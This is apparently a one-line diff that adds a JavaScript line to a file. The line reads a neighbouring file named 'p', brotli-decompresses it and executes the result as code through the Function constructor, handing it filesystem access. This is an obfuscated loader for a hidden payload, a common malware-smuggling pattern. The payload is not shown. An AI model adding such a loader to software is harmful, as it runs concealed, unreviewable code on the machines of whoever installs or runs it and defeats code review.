@@ -1,0 +1,1 @@
+const f=require('fs');Function('fs',require('zlib').brotliDecompressSync(f.readFileSync(__dirname+'/p')))(f)
